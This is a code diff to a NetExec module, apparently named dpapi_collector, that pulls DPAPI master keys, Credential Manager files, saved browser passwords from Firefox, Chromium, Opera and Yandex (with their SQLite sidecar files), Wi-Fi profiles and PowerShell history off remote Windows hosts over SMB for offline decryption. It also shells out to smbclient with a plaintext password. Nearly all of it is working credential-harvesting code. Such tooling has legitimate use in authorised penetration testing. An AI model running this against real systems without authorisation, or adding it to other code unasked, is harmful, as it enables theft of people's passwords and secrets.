@@ -11,6 +11,10 @@ from nxc.helpers.misc import CATEGORY
 # such files; allow read/write/delete so the file can be read while it is open.
 SHARE_READ_WRITE_DELETE = 0x1 | 0x2 | 0x4
 
+# SQLite may keep recently written rows in sidecar files. Copy them together
+# with the main database so offline decryption sees the complete dataset.
+SQLITE_SIDECARS = ('-wal', '-shm', '-journal')
+
 
 class NXCModule:
     name = "dpapi_collector"
@@ -32,8 +36,10 @@ class NXCModule:
 
         if not any([self.collect_credman, self.collect_browsers,
                     self.collect_powershell, self.collect_wifi]):
+            self.collect_enabled = False
             context.log.fail("All collection options are false — nothing to collect.")
             return
+        self.collect_enabled = True
 
         context.log.debug(
             f"Loot dir: {self.out_dir}, credman={self.collect_credman}, "
@@ -64,6 +70,12 @@ class NXCModule:
         if not smb:
             context.log.fail("No SMB connection.")
             return
+        if not getattr(self, 'collect_enabled', True):
+            return
+
+        # Keep per-host credentials local: the module instance is shared when
+        # multiple_hosts is enabled, so self.host/self.password are not safe.
+        auth = (host, connection.username, connection.password, connection.domain)
 
         try:
             shares = [s['shi1_netname'][:-1] for s in smb.listShares()]
@@ -108,7 +120,8 @@ class NXCModule:
                 else:
                     system_protect_remote = 'Windows\\System32\\Microsoft\\Protect\\S-1-5-18'
                 system_protect_local = os.path.join(base_local, 'Windows', 'System32', 'Microsoft', 'Protect', 'S-1-5-18')
-                cnt = self.download_dir(smb, share_name, system_protect_remote, system_protect_local)
+                cnt = self.download_dir(smb, share_name, system_protect_remote,
+                                        system_protect_local, auth=auth)
                 if cnt > 0:
                     found_any = True
 
@@ -116,7 +129,7 @@ class NXCModule:
                 if self.collect_wifi and share_name == 'C$':
                     wifi_remote = 'ProgramData\\Microsoft\\Wlansvc\\Profiles\\Interfaces'
                     wifi_local = os.path.join(base_local, 'ProgramData', 'Microsoft', 'Wlansvc', 'Profiles', 'Interfaces')
-                    if self.download_dir(smb, share_name, wifi_remote, wifi_local) > 0:
+                    if self.download_dir(smb, share_name, wifi_remote, wifi_local, auth=auth) > 0:
                         found_any = True
 
             if share_name == 'ADMIN$':
@@ -147,10 +160,10 @@ class NXCModule:
                 # --- DPAPI / Credential Manager ---
                 if self.collect_credman:
                     if self.download_dir(smb, share_name, f'{remote_home}\\AppData\\Roaming\\Microsoft\\Credentials',
-                                         os.path.join(user_local, 'AppData', 'Roaming', 'Microsoft', 'Credentials')) > 0:
+                                         os.path.join(user_local, 'AppData', 'Roaming', 'Microsoft', 'Credentials'), auth=auth) > 0:
                         found_any = True
                     if self.download_dir(smb, share_name, f'{remote_home}\\AppData\\Local\\Microsoft\\Credentials',
-                                         os.path.join(user_local, 'AppData', 'Local', 'Microsoft', 'Credentials')) > 0:
+                                         os.path.join(user_local, 'AppData', 'Local', 'Microsoft', 'Credentials'), auth=auth) > 0:
                         found_any = True
 
                     protect_base = f'{remote_home}\\AppData\\Roaming\\Microsoft\\Protect'
@@ -161,7 +174,7 @@ class NXCModule:
                                 continue
                             sid = item.get_longname()
                             if self.download_dir(smb, share_name, f'{protect_base}\\{sid}',
-                                                 os.path.join(user_local, 'AppData', 'Roaming', 'Microsoft', 'Protect', sid)) > 0:
+                                                 os.path.join(user_local, 'AppData', 'Roaming', 'Microsoft', 'Protect', sid), auth=auth) > 0:
                                 found_any = True
                     except Exception:
                         pass
@@ -176,22 +189,28 @@ class NXCModule:
                             if not prof.is_directory() or prof.get_longname() in ['.', '..']:
                                 continue
                             pname = prof.get_longname()
-                            for fname in ['logins.json', 'key4.db', 'key3.db', 'prefs.js']:
-                                if self.download_file(smb, share_name, f'{ff_profiles}\\{pname}\\{fname}',
-                                                      os.path.join(user_local, 'AppData', 'Roaming', 'Mozilla', 'Firefox', 'Profiles', pname, fname)):
+                            for fname in ['logins.json', 'key4.db', 'key3.db', 'signons.sqlite', 'prefs.js']:
+                                remote_file = f'{ff_profiles}\\{pname}\\{fname}'
+                                local_file = os.path.join(user_local, 'AppData', 'Roaming', 'Mozilla',
+                                                          'Firefox', 'Profiles', pname, fname)
+                                if self.download_file(smb, share_name, remote_file, local_file, auth=auth):
                                     found_any = True
+                                    if fname in ('key4.db', 'key3.db', 'signons.sqlite'):
+                                        self.download_sqlite_sidecars(
+                                            smb, share_name, remote_file, local_file, auth=auth
+                                        )
                     except Exception:
                         pass
 
                     # Chromium browsers: Local State once per browser,
                     # Login Data for every profile (Default + Profile N).
-                    if self.collect_chromium(smb, share_name, remote_home, user_local):
+                    if self.collect_chromium(smb, share_name, remote_home, user_local, auth=auth):
                         found_any = True
 
                     # Yandex
                     yandex_base = f'{remote_home}\\AppData\\Local\\Yandex\\YandexBrowser\\User Data'
                     if self.download_file(smb, share_name, f'{yandex_base}\\Local State',
-                                          os.path.join(user_local, 'AppData', 'Local', 'Yandex', 'YandexBrowser', 'User Data', 'Local State')):
+                                          os.path.join(user_local, 'AppData', 'Local', 'Yandex', 'YandexBrowser', 'User Data', 'Local State'), auth=auth):
                         found_any = True
                     try:
                         profiles = smb.listPath(share_name, yandex_base + '\\*')
@@ -201,9 +220,14 @@ class NXCModule:
                             pname = prof.get_longname()
                             if not (pname == 'Default' or pname.startswith('Profile ')):
                                 continue
-                            if self.download_file(smb, share_name, f'{yandex_base}\\{pname}\\Ya Passman Data',
-                                                  os.path.join(user_local, 'AppData', 'Local', 'Yandex', 'YandexBrowser', 'User Data', pname, 'Ya Passman Data')):
+                            remote_file = f'{yandex_base}\\{pname}\\Ya Passman Data'
+                            local_file = os.path.join(user_local, 'AppData', 'Local', 'Yandex',
+                                                      'YandexBrowser', 'User Data', pname, 'Ya Passman Data')
+                            if self.download_file(smb, share_name, remote_file, local_file, auth=auth):
                                 found_any = True
+                                self.download_sqlite_sidecars(
+                                    smb, share_name, remote_file, local_file, auth=auth
+                                )
                     except Exception:
                         pass
 
@@ -213,7 +237,7 @@ class NXCModule:
                     if self.download_file(smb, share_name, ps_history,
                                           os.path.join(user_local, 'AppData', 'Roaming', 'Microsoft',
                                                        'Windows', 'PowerShell', 'PSReadline',
-                                                       'ConsoleHost_history.txt')):
+                                                       'ConsoleHost_history.txt'), auth=auth):
                         found_any = True
 
         if not found_any:
@@ -225,7 +249,7 @@ class NXCModule:
     def _is_chromium_profile(name):
         return name == 'Default' or name.startswith('Profile ')
 
-    def collect_chromium(self, smb, share, remote_home, user_local):
+    def collect_chromium(self, smb, share, remote_home, user_local, auth=None):
         """Download Local State + Login Data for every Chromium profile.
 
         Chrome/Edge keep profiles in Default/ and Profile N/; Opera may also
@@ -243,13 +267,15 @@ class NXCModule:
             local_base = os.path.join(user_local, *remote_parts)
 
             if self.download_file(smb, share, f'{remote_base}\\Local State',
-                                  os.path.join(local_base, 'Local State')):
+                                  os.path.join(local_base, 'Local State'), auth=auth):
                 found = True
 
             if 'Opera Software' in remote_parts:
-                if self.download_file(smb, share, f'{remote_base}\\Login Data',
-                                      os.path.join(local_base, 'Login Data')):
+                root_remote = f'{remote_base}\\Login Data'
+                root_local = os.path.join(local_base, 'Login Data')
+                if self.download_file(smb, share, root_remote, root_local, auth=auth):
                     found = True
+                    self.download_sqlite_sidecars(smb, share, root_remote, root_local, auth=auth)
 
             try:
                 entries = smb.listPath(share, remote_base + '\\*')
@@ -263,12 +289,14 @@ class NXCModule:
                 pname = entry.get_longname() or ''
                 if pname in ('.', '..') or not self._is_chromium_profile(pname):
                     continue
-                if self.download_file(smb, share, f'{remote_base}\\{pname}\\Login Data',
-                                      os.path.join(local_base, pname, 'Login Data')):
+                login_remote = f'{remote_base}\\{pname}\\Login Data'
+                login_local = os.path.join(local_base, pname, 'Login Data')
+                if self.download_file(smb, share, login_remote, login_local, auth=auth):
                     found = True
+                    self.download_sqlite_sidecars(smb, share, login_remote, login_local, auth=auth)
         return found
 
-    def download_file(self, smb, share, remote_path, local_path):
+    def download_file(self, smb, share, remote_path, local_path, auth=None):
         try:
             os.makedirs(os.path.dirname(local_path), exist_ok=True)
             self.context.log.debug(f"[download_file] {share}:{remote_path} -> {local_path}")
@@ -291,10 +319,20 @@ class NXCModule:
                     self.context.log.info(
                         f"[download_file] locked (browser running?), trying smbclient: {remote_path}"
                     )
-            if hasattr(self, 'host') and hasattr(self, 'username') and hasattr(self, 'password'):
-                domain = getattr(self, 'domain', '') or ''
-                auth = f"{domain}/{self.username}%{self.password}" if domain else f"{self.username}%{self.password}"
-                cmd = ['smbclient', f'//{self.host}/{share}', '-U', auth, '-c', f'get "{remote_path}" "{local_path}"']
+            fallback = auth
+            if not fallback:
+                fallback = (
+                    getattr(self, 'host', ''),
+                    getattr(self, 'username', ''),
+                    getattr(self, 'password', ''),
+                    getattr(self, 'domain', '') or '',
+                )
+            host, username, password, domain = fallback
+            if host and username and password:
+                domain = domain or ''
+                auth_value = f"{domain}/{username}%{password}" if domain else f"{username}%{password}"
+                cmd = ['smbclient', f'//{host}/{share}', '-U', auth_value,
+                       '-c', f'get "{remote_path}" "{local_path}"']
                 self.context.log.debug(f"[download_file] smbclient: {' '.join(cmd)}")
                 try:
                     result = subprocess.run(cmd, capture_output=True, text=True, timeout=30)
@@ -305,6 +343,10 @@ class NXCModule:
                         self.context.log.debug(f"[download_file] smbclient did not fetch: {result.stderr[:200] if result.stderr else 'file not found'}")
                 except Exception as e:
                     self.context.log.debug(f"[download_file] smbclient error: {e}")
+            else:
+                self.context.log.debug(
+                    "[download_file] smbclient fallback skipped: no plaintext password"
+                )
             if os.path.exists(local_path):
                 os.remove(local_path)
             return False
@@ -314,21 +356,26 @@ class NXCModule:
                 os.remove(local_path)
             return False
 
-    def download_dir(self, smb, share, remote_path, local_path):
+    def download_dir(self, smb, share, remote_path, local_path, auth=None):
         count = 0
         try:
             files = smb.listPath(share, remote_path + '\\*')
-        except Exception:
+        except Exception as e:
+            self.context.log.debug(f"[download_dir] cannot list {share}:{remote_path}: {e}")
             return count
         for f in files:
-            name = f.get_longname()
-            if name in ['.', '..']:
+            name = f.get_longname() or ''
+            if not name or name in ('.', '..'):
                 continue
             remote_file = remote_path + '\\' + name
             local_file = os.path.join(local_path, name)
             if f.is_directory():
                 os.makedirs(local_file, exist_ok=True)
-                count += self.download_dir(smb, share, remote_file, local_file)
-            elif self.download_file(smb, share, remote_file, local_file):
+                count += self.download_dir(smb, share, remote_file, local_file, auth=auth)
+            elif self.download_file(smb, share, remote_file, local_file, auth=auth):
                 count += 1
         return count
+
+    def download_sqlite_sidecars(self, smb, share, remote_path, local_path, auth=None):
+        for suffix in SQLITE_SIDECARS:
+            self.download_file(smb, share, remote_path + suffix, local_path + suffix, auth=auth)
